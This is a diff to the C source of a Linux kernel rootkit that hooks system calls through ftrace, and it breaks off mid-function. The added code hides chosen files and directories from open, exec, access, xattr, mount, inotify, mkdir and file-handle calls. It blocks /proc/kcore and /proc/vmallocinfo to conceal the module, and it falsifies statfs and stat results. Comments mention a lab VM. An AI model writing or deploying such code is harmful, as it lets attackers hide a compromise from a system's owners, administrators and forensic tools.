@@ -5,6 +5,8 @@
 #include "../include/boot_camouflage.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/hidden_inodes.h"
+#include "../include/clear_taint_dmesg.h"
 
 #define PATH_BUF_SIZE 256
 
@@ -45,6 +47,76 @@ static asmlinkage long (*orig_truncate32)(const struct pt_regs *);
 static asmlinkage long (*orig_execve)(const struct pt_regs *);
 static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
+
+/* Whole-file secrets under /proc: no filtered view is safe. /proc/kcore is
+ * process memory (module text lives in it) and /proc/vmallocinfo maps the
+ * module_alloc region.
+ *
+ * Checking the raw string's basename is NOT enough: a symlink with an
+ * innocent name resolves straight to both (`ln -s /proc/kcore /tmp/x;
+ * head /tmp/x` returned ELF on the lab VM while armed). Resolve the path the
+ * same way should_hide_path_at() does, so aliases, ".." and symlinks are all
+ * judged on their target. */
+/* Kernel-string twin for INT3 context: no __getname/canon (sleepable).
+ * A /proc/ path whose basename is kcore/vmallocinfo is a whole-file
+ * secret; d_path on procfs always yields the /proc path, so the basename
+ * check alone is exact for this decision. */
+notrace bool is_blocked_proc_path_kern(const char *path)
+{
+    const char *base;
+    if (!path || strncmp(path, "/proc/", 6) != 0)
+        return false;
+    base = strrchr(path, '/');
+    base = base ? base + 1 : path;
+    return strcmp(base, "kcore") == 0 || strcmp(base, "vmallocinfo") == 0;
+}
+
+notrace noinline bool is_blocked_proc_path(const char __user *pathname)
+{
+    char *buf, *canon;
+    long copied;
+    const char *base;
+    bool ret = false;
+
+    if (!pathname)
+        return false;
+    buf = __getname();
+    if (!buf)
+        return false;
+    copied = strncpy_from_user(buf, pathname, PATH_MAX - 1);
+    if (copied < 0)
+        goto out;
+    buf[PATH_MAX - 1] = '\0';
+
+    canon = __getname();
+    if (canon) {
+        if (nch_canon_path(AT_FDCWD, pathname, canon, PATH_MAX)) {
+            base = strrchr(canon, '/');
+            base = base ? base + 1 : canon;
+            /* d_path() on a procfs entry always reports the /proc path, so
+             * this is the only place the canonical name can hide something:
+             * /tmp/kcntl/kcore canonicalises to /tmp/kcntl/kcore and must
+             * stay readable. */
+            if ((strcmp(base, "kcore") == 0 ||
+                 strcmp(base, "vmallocinfo") == 0) &&
+                strncmp(canon, "/proc/", 6) == 0)
+                ret = true;
+        }
+        __putname(canon);
+    }
+    if (!ret) {
+        if (strncmp(buf, "/proc/", 6) == 0) {
+            base = strrchr(buf, '/');
+            base = base ? base + 1 : buf;
+            if (strcmp(base, "kcore") == 0 ||
+                strcmp(base, "vmallocinfo") == 0)
+                ret = true;
+        }
+    }
+out:
+    __putname(buf);
+    return ret;
+}
 
 static notrace noinline bool is_hidden_proc_path(const char __user *pathname)
 {
@@ -114,14 +186,18 @@ static notrace asmlinkage long hook_open(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->di;
     int flags = (int)regs->si;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(AT_FDCWD, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_open(regs);
+    {
+        long r = orig_open(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(AT_FDCWD, pathname);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hook_open32(const struct pt_regs *regs)
@@ -129,14 +205,18 @@ static notrace asmlinkage long hook_open32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->bx;
     int flags = (int)regs->cx;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(AT_FDCWD, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_open32(regs);
+    {
+        long r = orig_open32(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(AT_FDCWD, pathname);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hook_open32_compat(const struct pt_regs *regs)
@@ -144,14 +224,18 @@ static notrace asmlinkage long hook_open32_compat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->bx;
     int flags = (int)regs->cx;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(AT_FDCWD, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_open32_compat(regs);
+    {
+        long r = orig_open32_compat(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(AT_FDCWD, pathname);
+        return r;
+    }
 }
 
 /* Content protection for the live initrd and zz-netcore: a write-intent
@@ -179,30 +263,41 @@ static notrace bool nch_path_exists(int dfd, const char __user *pathname)
     return true;
 }
 
+
 /* creat(2) = O_CREAT|O_WRONLY|O_TRUNC: block it for an existing hidden
  * target (the open gate would otherwise be bypassed). */
 static notrace asmlinkage long hook_creat(const struct pt_regs *regs)
 {
     const char __user *p = (const char __user *)regs->di;
-    if (is_hidden_proc_path(p))
+    if (is_blocked_proc_path(p) || is_hidden_proc_path(p))
         return -ENOENT;
     if (should_hide_path(p) && nch_path_exists(AT_FDCWD, p))
         return -ENOENT;
     if (nch_write_blocked(AT_FDCWD, p))
         return -ENOENT;
-    return orig_creat(regs);
+    {
+        long r = orig_creat(regs);
+        if (r >= 0)
+            nch_ino_add_path(AT_FDCWD, p);
+        return r;
+    }
 }
 
 static notrace asmlinkage long hook_creat32(const struct pt_regs *regs)
 {
     const char __user *p = (const char __user *)regs->bx;
-    if (is_hidden_proc_path(p))
+    if (is_blocked_proc_path(p) || is_hidden_proc_path(p))
         return -ENOENT;
     if (should_hide_path(p) && nch_path_exists(AT_FDCWD, p))
         return -ENOENT;
     if (nch_write_blocked(AT_FDCWD, p))
         return -ENOENT;
-    return orig_creat32(regs);
+    {
+        long r = orig_creat32(regs);
+        if (r >= 0)
+            nch_ino_add_path(AT_FDCWD, p);
+        return r;
+    }
 }
 
 /* truncate(2) erases content without an open: it must honor both hiding
@@ -230,14 +325,18 @@ static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->si;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(dfd, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_openat(regs);
+    {
+        long r = orig_openat(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(dfd, pathname);
+        return r;
+    }
 }
 
 
@@ -248,7 +347,7 @@ static notrace asmlinkage long hook_readlinkat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->si;
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_readlinkat(regs);
 }
@@ -258,7 +357,7 @@ static notrace asmlinkage long hook_access(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->di;
     if (should_hide_path(pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_access(regs);
 }
@@ -270,7 +369,7 @@ static notrace asmlinkage long hook_faccessat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->si;
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat(regs);
 }
@@ -282,7 +381,7 @@ static notrace asmlinkage long hook_faccessat2(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->si;
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat2(regs);
 }
@@ -294,14 +393,18 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(dfd, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_openat32(regs);
+    {
+        long r = orig_openat32(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(dfd, pathname);
+        return r;
+    }
 }
 
 
@@ -312,14 +415,18 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(dfd, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_openat32_compat(regs);
+    {
+        long r = orig_openat32_compat(regs);
+        if (r >= 0 && (flags & O_CREAT))
+            nch_ino_add_path(dfd, pathname);
+        return r;
+    }
 }
 
 
@@ -330,7 +437,7 @@ static notrace asmlinkage long hook_readlinkat32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_readlinkat32(regs);
 }
@@ -340,7 +447,7 @@ static notrace asmlinkage long hook_access32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->bx;
     if (should_hide_path(pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_access32(regs);
 }
@@ -355,12 +462,11 @@ static notrace asmlinkage long hook_openat2_32(const struct pt_regs *regs)
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
     if (should_hide_path_at(dfd, pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(dfd, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_openat2_32(regs);
 }
@@ -372,7 +478,7 @@ static notrace asmlinkage long hook_faccessat2_32(const struct pt_regs *regs)
 
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat2_32(regs);
 }
@@ -384,7 +490,7 @@ static notrace asmlinkage long hook_faccessat32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     if (should_hide_path_at(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat32(regs);
 }
@@ -403,12 +509,11 @@ static asmlinkage long hook_openat2(const struct pt_regs *regs)
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
     if (should_hide_path_at(dfd, pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY) ||
-         nch_path_exists(dfd, pathname)))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
-    if (is_hidden_proc_path(pathname))
+    if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_openat2(regs);
 }
@@ -482,14 +587,21 @@ static notrace void execve_precheck_filename(const char __user *filename)
 
 static notrace asmlinkage long hook_execve(const struct pt_regs *regs)
 {
-    execve_precheck_filename((const char __user *)regs->di);
+    const char __user *p = (const char __user *)regs->di;
+    /* A successful exec of a hidden path is a direct existence oracle. */
+    if (should_hide_path(p))
+        return -ENOENT;
+    execve_precheck_filename(p);
     return orig_execve(regs);
 }
 
 static notrace asmlinkage long hook_execveat(const struct pt_regs *regs)
 {
     /* execveat(dirfd, pathname, ...) — pathname in si */
-    execve_precheck_filename((const char __user *)regs->si);
+    const char __user *p = (const char __user *)regs->si;
+    if (should_hide_path_at((int)regs->di, p))
+        return -ENOENT;
+    execve_precheck_filename(p);
     return orig_execveat(regs);
 }
 /* hook_acct_process — suppress process accounting records for hidden processes.
@@ -527,7 +639,14 @@ static notrace void hook_acct_process(void)
  */
 static notrace bool nch_path_blocked(const char __user *p)
 {
-    return p && (should_hide_path(p) || is_hidden_proc_path(p));
+    return p && (should_hide_path(p) || is_blocked_proc_path(p) || is_hidden_proc_path(p));
+}
+
+/* Creation gate: existing hidden destinations must not leak EEXIST while
+ * lookup hooks report ENOENT. New hidden-pattern names remain creatable. */
+static notrace bool nch_create_blocked(int dfd, const char __user *p)
+{
+    return p && nch_path_exists(dfd, p) && should_hide_path_at(dfd, p);
 }
 
 static asmlinkage long (*orig_link)(const struct pt_regs *);
@@ -542,6 +661,13 @@ static asmlinkage long (*orig_utimensat)(const struct pt_regs *);
 static asmlinkage long (*orig_utimes)(const struct pt_regs *);
 static asmlinkage long (*orig_futimesat)(const struct pt_regs *);
 static asmlinkage long (*orig_name_to_handle_at)(const struct pt_regs *);
+/* A file handle captured before the module armed can be opened afterwards
+ * without ever naming a path, so the open/stat denial is bypassed entirely
+ * (name_to_handle_at being denied only stops NEW handles). Deny open_by_handle_at
+ * for any inode the lookup hooks would refuse to show. */
+static asmlinkage long (*orig_open_by_handle_at)(const struct pt_regs *);
+static asmlinkage long (*orig_open_by_handle_at32)(const struct pt_regs *);
+static asmlinkage long (*orig_open_by_handle_at32_compat)(const struct pt_regs *);
 
 static asmlinkage long (*orig_link32)(const struct pt_regs *);
 static asmlinkage long (*orig_linkat32)(const struct pt_regs *);
@@ -556,6 +682,170 @@ static asmlinkage long (*orig_utimes32)(const struct pt_regs *);
 static asmlinkage long (*orig_futimesat32)(const struct pt_regs *);
 static asmlinkage long (*orig_name_to_handle_at32)(const struct pt_regs *);
 
+
+static asmlinkage long (*orig_compat_sys_statfs32)(const struct pt_regs *);
+static asmlinkage long (*orig_compat_sys_statfs6432)(const struct pt_regs *);
+static asmlinkage long (*orig_lchown1632)(const struct pt_regs *);
+static asmlinkage long (*orig_chown1632)(const struct pt_regs *);
+static asmlinkage long (*orig_utimes_time3232)(const struct pt_regs *);
+static asmlinkage long (*orig_futimesat_time3232)(const struct pt_regs *);
+static asmlinkage long (*orig_utimensat_time3232)(const struct pt_regs *);
+
+static notrace asmlinkage long hook_compat_sys_statfs32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_compat_sys_statfs32(regs);
+}
+
+
+static notrace asmlinkage long hook_compat_sys_statfs6432(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_compat_sys_statfs6432(regs);
+}
+
+
+static notrace asmlinkage long hook_lchown1632(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_lchown1632(regs);
+}
+
+
+static notrace asmlinkage long hook_chown1632(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_chown1632(regs);
+}
+
+
+static notrace asmlinkage long hook_utimes_time3232(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_utimes_time3232(regs);
+}
+
+
+static notrace asmlinkage long hook_futimesat_time3232(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_futimesat_time3232(regs);
+}
+
+
+static notrace asmlinkage long hook_utimensat_time3232(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_utimensat_time3232(regs);
+}
+
+
+
+/* --- class-completeness hooks (scripts/syscall_surface.py ratchet) -------
+ * The review loop kept finding the next member of a syscall family (link ->
+ * statfs -> xattr -> inotify). Every path-taking syscall that can reveal a
+ * hidden path is denied here, generated from one macro so the audit and the
+ * implementation cannot drift apart. Each symbol needs its own orig pointer
+ * (the ftrace installer writes the resolved address into it).
+ */
+#define NCH_DENY_PATH1(nm, reg) \
+    static asmlinkage long (*orig_##nm)(const struct pt_regs *); \
+    static notrace asmlinkage long hook_##nm(const struct pt_regs *regs) \
+    { \
+        if (nch_path_blocked((const char __user *)regs->reg)) \
+            return -ENOENT; \
+        return orig_##nm(regs); \
+    }
+#define NCH_DENY_DFD_PATH(nm, dfdreg, pathreg) \
+    static asmlinkage long (*orig_##nm)(const struct pt_regs *); \
+    static notrace asmlinkage long hook_##nm(const struct pt_regs *regs) \
+    { \
+        if (should_hide_path_at((int)regs->dfdreg, \
+                                (const char __user *)regs->pathreg)) \
+            return -ENOENT; \
+        return orig_##nm(regs); \
+    }
+#define NCH_CREATE_PATH1(nm, reg) \
+    static asmlinkage long (*orig_##nm)(const struct pt_regs *); \
+    static notrace asmlinkage long hook_##nm(const struct pt_regs *regs) \
+    { \
+        const char __user *p = (const char __user *)regs->reg; \
+        long r; \
+        if (nch_create_blocked(AT_FDCWD, p)) \
+            return -ENOENT; \
+        r = orig_##nm(regs); \
+        if (r == 0) \
+            nch_ino_add_path(AT_FDCWD, p); \
+        return r; \
+    }
+#define NCH_CREATE_DFD_PATH(nm, dfdreg, pathreg) \
+    static asmlinkage long (*orig_##nm)(const struct pt_regs *); \
+    static notrace asmlinkage long hook_##nm(const struct pt_regs *regs) \
+    { \
+        int d = (int)regs->dfdreg; \
+        const char __user *p = (const char __user *)regs->pathreg; \
+        long r; \
+        if (nch_create_blocked(d, p)) \
+            return -ENOENT; \
+        r = orig_##nm(regs); \
+        if (r == 0) \
+            nch_ino_add_path(d, p); \
+        return r; \
+    }
+
+/* x64 */
+NCH_DENY_PATH1(x64_getxattr, di)
+NCH_DENY_PATH1(x64_lgetxattr, di)
+NCH_DENY_PATH1(x64_listxattr, di)
+NCH_DENY_PATH1(x64_llistxattr, di)
+NCH_DENY_PATH1(x64_utime, di)
+NCH_DENY_PATH1(x64_chroot, di)
+NCH_DENY_DFD_PATH(x64_fchmodat2, di, si)
+NCH_DENY_PATH1(x64_inotify_add_watch, si)
+NCH_DENY_DFD_PATH(x64_fanotify_mark, r10, r8)
+/* ia32 */
+NCH_DENY_PATH1(ia32_getxattr, bx)
+NCH_DENY_PATH1(ia32_lgetxattr, bx)
+NCH_DENY_PATH1(ia32_listxattr, bx)
+NCH_DENY_PATH1(ia32_llistxattr, bx)
+NCH_DENY_PATH1(ia32_inotify_add_watch, cx)
+NCH_DENY_DFD_PATH(ia32_fanotify_mark, si, di)
+NCH_DENY_PATH1(ia32_compat_execve, bx)
+NCH_DENY_DFD_PATH(ia32_compat_execveat, bx, cx)
+NCH_DENY_PATH1(x64_setxattr, di)
+NCH_DENY_PATH1(x64_lsetxattr, di)
+NCH_DENY_PATH1(x64_removexattr, di)
+NCH_DENY_PATH1(x64_lremovexattr, di)
+NCH_DENY_PATH1(ia32_setxattr, bx)
+NCH_DENY_PATH1(ia32_lsetxattr, bx)
+NCH_DENY_PATH1(ia32_removexattr, bx)
+NCH_DENY_PATH1(ia32_lremovexattr, bx)
+NCH_DENY_PATH1(x64_rmdir, di)
+NCH_DENY_PATH1(ia32_rmdir, bx)
+NCH_DENY_PATH1(ia32_chroot, bx)
+
+static asmlinkage long (*orig_ia32_compat_truncate)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_compat_truncate(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_ia32_compat_truncate(regs);
+}
+
+static asmlinkage long (*orig_ia32_fchmodat2)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_fchmodat2(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_ia32_fchmodat2(regs);
+}
 
 static notrace asmlinkage long hook_link32(const struct pt_regs *regs)
 {
@@ -651,6 +941,140 @@ static notrace asmlinkage long hook_name_to_handle_at32(const struct pt_regs *re
         return -ENOENT;
     return orig_name_to_handle_at32(regs);
 }
+
+/* --- mkdir/mknod/symlink and the mount namespace path surface ------------
+ * Existing hidden destinations would expose EEXIST while lookup reports
+ * ENOENT. New hidden-pattern names remain creatable, like hook_creat.
+ */
+NCH_CREATE_PATH1(x64_mkdir, di)
+NCH_CREATE_DFD_PATH(x64_mkdirat, di, si)
+NCH_CREATE_PATH1(x64_mknod, di)
+NCH_CREATE_DFD_PATH(x64_mknodat, di, si)
+NCH_CREATE_PATH1(x64_symlink, si)          /* the new name is arg 2 */
+NCH_CREATE_PATH1(ia32_mkdir, bx)
+NCH_CREATE_DFD_PATH(ia32_mkdirat, bx, cx)
+NCH_CREATE_PATH1(ia32_mknod, bx)
+NCH_CREATE_DFD_PATH(ia32_mknodat, bx, cx)
+NCH_CREATE_PATH1(ia32_symlink, cx)
+static asmlinkage long (*orig_x64_symlinkat)(const struct pt_regs *);
+static notrace asmlinkage long hook_x64_symlinkat(const struct pt_regs *regs)
+{
+    /* symlinkat(target=di, newdfd=si, linkpath=dx) */
+    int d = (int)regs->si;
+    const char __user *p = (const char __user *)regs->dx;
+    long r;
+    if (nch_create_blocked(d, p))
+        return -ENOENT;
+    r = orig_x64_symlinkat(regs);
+    if (r == 0)
+        nch_ino_add_path(d, p);
+    return r;
+}
+static asmlinkage long (*orig_ia32_symlinkat)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_symlinkat(const struct pt_regs *regs)
+{
+    /* ia32 symlinkat(target=bx, newdfd=cx, linkpath=dx) */
+    int d = (int)regs->cx;
+    const char __user *p = (const char __user *)regs->dx;
+    long r;
+    if (nch_create_blocked(d, p))
+        return -ENOENT;
+    r = orig_ia32_symlinkat(regs);
+    if (r == 0)
+        nch_ino_add_path(d, p);
+    return r;
+}
+
+static asmlinkage long (*orig_x64_mount)(const struct pt_regs *);
+static notrace asmlinkage long hook_x64_mount(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di) ||
+        nch_path_blocked((const char __user *)regs->si))
+        return -ENOENT;
+    return orig_x64_mount(regs);
+}
+static asmlinkage long (*orig_ia32_mount)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_mount(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx) ||
+        nch_path_blocked((const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_ia32_mount(regs);
+}
+NCH_DENY_PATH1(x64_umount, di)
+NCH_DENY_PATH1(ia32_umount, bx)
+NCH_DENY_PATH1(ia32_oldumount, bx)
+static asmlinkage long (*orig_x64_pivot_root)(const struct pt_regs *);
+static notrace asmlinkage long hook_x64_pivot_root(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di) ||
+        nch_path_blocked((const char __user *)regs->si))
+        return -ENOENT;
+    return orig_x64_pivot_root(regs);
+}
+static asmlinkage long (*orig_ia32_pivot_root)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_pivot_root(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx) ||
+        nch_path_blocked((const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_ia32_pivot_root(regs);
+}
+NCH_DENY_PATH1(x64_swapon, di)
+NCH_DENY_PATH1(ia32_swapon, bx)
+NCH_DENY_PATH1(x64_quotactl, si)
+NCH_DENY_PATH1(ia32_quotactl, cx)
+NCH_DENY_DFD_PATH(x64_open_tree, di, si)
+NCH_DENY_DFD_PATH(ia32_open_tree, bx, cx)
+NCH_DENY_DFD_PATH(x64_fspick, di, si)
+NCH_DENY_DFD_PATH(ia32_fspick, bx, cx)
+NCH_DENY_DFD_PATH(x64_mount_setattr, di, si)
+NCH_DENY_DFD_PATH(ia32_mount_setattr, bx, cx)
+static asmlinkage long (*orig_x64_move_mount)(const struct pt_regs *);
+static notrace asmlinkage long hook_x64_move_mount(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->si) ||
+        nch_path_blocked((const char __user *)regs->r10))
+        return -ENOENT;
+    return orig_x64_move_mount(regs);
+}
+static asmlinkage long (*orig_ia32_move_mount)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_move_mount(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->cx) ||
+        nch_path_blocked((const char __user *)regs->si))
+        return -ENOENT;
+    return orig_ia32_move_mount(regs);
+}
+/* ia32 truncate64 (nr 193): path in bx, no dirfd. */
+static asmlinkage long (*orig_ia32_truncate64)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_truncate64(const struct pt_regs *regs)
+{
+    if (should_hide_path((const char __user *)regs->bx) ||
+        unlink_path_is_protected((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_ia32_truncate64(regs);
+}
+/* ia32 fstat64 (nr 197): fd-based, 96-byte struct stat64; apply the initrd
+ * camo like stat64 so the 32-bit fstat cannot leak the real size/ctime. */
+static asmlinkage long (*orig_ia32_fstat64)(const struct pt_regs *);
+static notrace asmlinkage long hook_ia32_fstat64(const struct pt_regs *regs)
+{
+    long ret = orig_ia32_fstat64(regs);
+    if (ret == 0 && regs->cx) {
+        struct nch_stat64_ia32 *kb = kmalloc(96, GFP_KERNEL);
+        if (kb) {
+            if (copy_from_user(kb, (void __user *)regs->cx, 96) == 0 &&
+                bc_stat_hit(kb->st_ino, kb->st_dev)) {
+                bc_stat_fix64_ia32(kb);
+                if (copy_to_user((void __user *)regs->cx, kb, 96) != 0)
+                    ret = -EFAULT;
+            }
+            kfree(kb);
+        }
+    }
+    return ret;
+}
 static notrace asmlinkage long hook_link(const struct pt_regs *regs)
 {
     if (nch_path_blocked((const char __user *)regs->di) ||
@@ -668,11 +1092,58 @@ static notrace asmlinkage long hook_linkat(const struct pt_regs *regs)
     return orig_linkat(regs);
 }
 
+
+
 static notrace asmlinkage long hook_statfs(const struct pt_regs *regs)
 {
     if (nch_path_blocked((const char __user *)regs->di))
         return -ENOENT;
     return orig_statfs(regs);
+}
+
+/* statfs-family accounting choke point.
+ *
+ * vfs_statfs() does NOT work here: on 6.8 the syscall path inlines the
+ * work into vfs_statfs.part.0.isra.0 and the exported vfs_statfs is only
+ * a thin caller, so an ftrace hook on the exported symbol never runs for
+ * a real statfs(2) (measured: df-i delta still +5 with the hook armed).
+ * user_statfs() and fd_statfs() are the actual per-syscall entry points
+ * and both are exported. The buffer is a real struct kstatfs, so 32/64-bit
+ * layout differences are already handled by the kernel below us. */
+static int (*orig_user_statfs)(const char __user *, struct kstatfs *);
+static int (*orig_fd_statfs)(unsigned int, struct kstatfs *);
+static notrace int hook_user_statfs(const char __user *pathname,
+                                    struct kstatfs *buf)
+{
+    struct path path;
+    int rc;
+    unsigned long saved = 0;
+    bool have = false;
+
+    if (pathname && buf && user_path_at(AT_FDCWD, pathname, LOOKUP_FOLLOW, &path) == 0) {
+        saved = (unsigned long)path.dentry->d_sb;
+        have = true;
+        path_put(&path);
+    }
+    rc = orig_user_statfs(pathname, buf);
+    if (rc == 0 && have && nch_sb_has_hidden((struct super_block *)saved))
+        nch_statfs_adjust(buf, (struct super_block *)saved);
+    return rc;
+}
+static notrace int hook_fd_statfs(unsigned int fd, struct kstatfs *buf)
+{
+    struct fd f;
+    struct super_block *sb = NULL;
+    int rc;
+
